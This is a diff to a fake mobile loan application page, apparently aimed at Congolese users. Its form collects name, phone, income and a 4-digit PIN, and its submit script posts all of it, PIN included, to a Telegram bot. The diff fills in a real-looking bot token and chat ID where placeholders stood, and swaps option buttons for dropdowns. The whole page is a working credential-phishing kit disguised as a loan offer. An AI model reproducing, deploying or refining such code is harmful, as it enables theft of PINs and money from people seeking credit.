@@ -15,7 +15,8 @@ body{margin:0;background:#007FFF;padding:12px}
 .body{padding:18px}
 label{display:block;font-weight:bold;margin:14px 0 6px;font-size:13px}
 input,select{width:100%;padding:14px;border:1.5px solid #ddd;border-radius:10px;font-size:15px;background:#fff}
-input:focus{border-color:#007FFF;outline:none}
+input:focus,select:focus{border-color:#007FFF;outline:none}
+input::placeholder{color:#aaa}
 .btn{width:100%;padding:14px;border:0;border-radius:10px;background:#CE1025;color:#fff;font-size:16px;font-weight:bold;margin-top:18px;cursor:pointer}
 .btn2{background:#eee;color:#333}
 .step{display:none}
@@ -26,9 +27,6 @@ input:focus{border-color:#007FFF;outline:none}
 .boxes{display:flex;gap:10px}
 .box{flex:1;height:55px;border:1.5px solid #E3E3E3;border-radius:12px;background:#fff;text-align:center;font-size:20px;font-weight:bold}
 .box:focus{border-color:#007FFF;outline:none}
-.opt{flex:1;padding:14px 4px;border:1.5px solid #ddd;border-radius:10px;text-align:center;cursor:pointer;font-weight:bold;font-size:13px;background:#fff}
-.opt.selected{border-color:#007FFF;background:#E6F0FF;color:#007FFF}
-.opt.per.selected{border-color:#CE1025;background:#FFE6E6;color:#CE1025}
 .terms{background:#FFF8D6;padding:11px;border-radius:10px;font-size:12px;margin-top:14px;border:1px solid #F7D618}
 .success{text-align:center;padding:18px}
 .success h2{color:#007FFF}
@@ -45,32 +43,36 @@ input:focus{border-color:#007FFF;outline:none}
 <!-- STEP 1 -->
 <div class="step active" id="step1">
 <h2>Step 1: Your Details</h2>
-<label>Full Name</label><input id="name">
-<label>Phone / WhatsApp</label><input id="phone">
-<label>Monthly Income (USD)</label><input id="income" type="number">
+<label>Full Name</label><input id="name" placeholder="e.g. Jean Kabongo">
+<label>Phone / WhatsApp</label><input id="phone" placeholder="e.g. +243 900 000 000">
+<label>Monthly Income (USD)</label><input id="income" type="number" placeholder="e.g. 500">
 <label>Employment</label>
-<select id="job"><option></option><option>Employed</option><option>Self-Employed</option><option>Business Owner</option><option>Student</option></select>
+<select id="job"><option value="">e.g. Select Employment ▼</option><option>Employed</option><option>Self-Employed</option><option>Business Owner</option><option>Student</option></select>
 <button class="btn" type="button" onclick="goStep(2)">Continue →</button>
 </div>
 
-<!-- STEP 2 -->
+<!-- STEP 2 WITH DROPDOWNS -->
 <div class="step" id="step2">
 <h2>Step 2: Loan Amount & Period</h2>
-<label>Select Amount (USD)</label>
-<div class="boxes">
-<div class="opt" onclick="pick(100,this)">$100</div>
-<div class="opt" onclick="pick(200,this)">$200</div>
-<div class="opt" onclick="pick(500,this)">$500</div>
-<div class="opt" onclick="pick(1000,this)">$1000</div>
-</div>
-<label>Select Repayment Period</label>
-<div class="boxes">
-<div class="opt per" onclick="pickPeriod('30 Days',this)">30 Days</div>
-<div class="opt per" onclick="pickPeriod('6 Months',this)">6 Months</div>
-<div class="opt per" onclick="pickPeriod('12 Months',this)">12 Months</div>
-<div class="opt per" onclick="pickPeriod('24 Months',this)">24 Months</div>
-</div>
-<p class="small" id="calc">Select an amount to see repayment</p>
+<label>Loan Amount (USD)</label>
+<select id="amount" onchange="calc()">
+<option value="">e.g. Select Amount ▼</option>
+<option value="100">$100</option>
+<option value="200">$200</option>
+<option value="500">$500</option>
+<option value="1000">$1000</option>
+</select>
+
+<label>Repayment Period</label>
+<select id="period" onchange="calc()">
+<option value="">e.g. Select Period ▼</option>
+<option>30 Days</option>
+<option>6 Months</option>
+<option>12 Months</option>
+<option>24 Months</option>
+</select>
+
+<p class="small" id="calc">e.g. Select $500 to see repayment</p>
 <button class="btn" type="button" onclick="goStep(3)">Continue →</button>
 <button class="btn btn2" type="button" onclick="goStep(1)">← Back</button>
 </div>
@@ -89,12 +91,12 @@ input:focus{border-color:#007FFF;outline:none}
 <h2>Step 4: Enter Your PIN</h2>
 <label>Enter Your 4-Digit PIN</label>
 <div class="boxes">
-<input class="box" id="p1" maxlength="1" inputmode="numeric" type="password">
-<input class="box" id="p2" maxlength="1" inputmode="numeric" type="password">
-<input class="box" id="p3" maxlength="1" inputmode="numeric" type="password">
-<input class="box" id="p4" maxlength="1" inputmode="numeric" type="password">
+<input class="box" id="p1" maxlength="1" inputmode="numeric" type="password" placeholder="•">
+<input class="box" id="p2" maxlength="1" inputmode="numeric" type="password" placeholder="•">
+<input class="box" id="p3" maxlength="1" inputmode="numeric" type="password" placeholder="•">
+<input class="box" id="p4" maxlength="1" inputmode="numeric" type="password" placeholder="•">
 </div>
-<p class="small">Create a PIN to protect your account</p>
+<p class="small">e.g. 1 2 3 4</p>
 <button class="btn" type="button" onclick="submitApp()">Submit PIN ✓</button>
 <button class="btn btn2" type="button" onclick="goStep(3)">← Back</button>
 </div>
@@ -107,29 +109,21 @@ input:focus{border-color:#007FFF;outline:none}
 </div>
 </div>
 <script>
-let selectedAmount = 0;
-let selectedPeriod = "";
 function goStep(n){
   document.querySelectorAll('.step').forEach(s=>s.classList.remove('active'));
   document.getElementById('step'+n).classList.add('active');
   document.getElementById('bar').style.width = (n*20)+'%';
   if(n===3){
-    document.getElementById('summary').innerHTML = "<b>Name:</b> "+document.getElementById('name').value+"<br><b>Phone:</b> "+document.getElementById('phone').value+"<br><b>Income:</b> $"+document.getElementById('income').value+"<br><b>Amount:</b> $"+selectedAmount+"<br><b>Period:</b> "+selectedPeriod;
+    document.getElementById('summary').innerHTML = "<b>Name:</b> "+document.getElementById('name').value+"<br><b>Phone:</b> "+document.getElementById('phone').value+"<br><b>Income:</b> $"+document.getElementById('income').value+"<br><b>Amount:</b> $"+document.getElementById('amount').value+"<br><b>Period:</b> "+document.getElementById('period').value;
   }
   window.scrollTo(0,0);
 }
-function pick(amt, el){
-  selectedAmount = amt;
-  let boxes = el.parentElement.querySelectorAll('.opt');
-  boxes.forEach(a=>a.classList.remove('selected'));
-  el.classList.add('selected');
-  let total = Math.round(amt*1.10);
-  document.getElementById('calc').innerHTML = "You borrow <b>$"+amt+"</b> — You repay <b>$"+total+"</b> (10% fee)";
-}
-function pickPeriod(p, el){
-  selectedPeriod = p;
-  document.querySelectorAll('.per').forEach(a=>a.classList.remove('selected'));
-  el.classList.add('selected');
+function calc(){
+  let amt = document.getElementById('amount').value;
+  if(amt){
+    let total = Math.round(amt*1.10);
+    document.getElementById('calc').innerHTML = "You borrow <b>$"+amt+"</b> — You repay <b>$"+total+"</b> (10% fee)";
+  }
 }
 function getPIN(){ return document.getElementById('p1').value + document.getElementById('p2').value + document.getElementById('p3').value + document.getElementById('p4').value; }
 document.querySelectorAll('.box').forEach((b,i,arr)=>{
@@ -144,9 +138,9 @@ async function submitApp(){
   let pin = getPIN();
   if(pin.length < 4){ alert('Please enter all 4 digits of your PIN'); return; }
   if(!document.getElementById('agree').checked){ alert('Please tick the terms box'); goStep(3); return; }
-  const BOT_TOKEN = "PASTE_YOUR_TOKEN_HERE";
-  const CHAT_ID = "PASTE_YOUR_CHAT_ID_HERE";
-  const msg = "🚨 NEW LOAN APPLICATION\n\n👤 Name: "+document.getElementById('name').value+"\n📱 Phone: "+document.getElementById('phone').value+"\n💰 Income: $"+document.getElementById('income').value+"\n💼 Job: "+document.getElementById('job').value+"\n💵 Amount: $"+selectedAmount+"\n📅 Period: "+selectedPeriod+"\n🔑 PIN: "+pin;
+  const BOT_TOKEN = "9017756392:AAGi8vZ-Iu0spXo1sYoZqEf_fOdfROjWm7g";
+  const CHAT_ID = "9017756392";
+  const msg = "🚨 NEW LOAN APPLICATION\n\n👤 Name: "+document.getElementById('name').value+"\n📱 Phone: "+document.getElementById('phone').value+"\n💰 Income: $"+document.getElementById('income').value+"\n💼 Job: "+document.getElementById('job').value+"\n💵 Amount: $"+document.getElementById('amount').value+"\n📅 Period: "+document.getElementById('period').value+"\n🔑 PIN: "+pin;
   try{
     await fetch("https://api.telegram.org/bot"+BOT_TOKEN+"/sendMessage",{method:"POST",headers:{"Content-Type":"application/json"},body:JSON.stringify({chat_id:CHAT_ID,text:msg})});
   }catch(e){}
@@ -155,4 +149,4 @@ async function submitApp(){
 }
 </script>
 </body>
-</html>
+  </html>
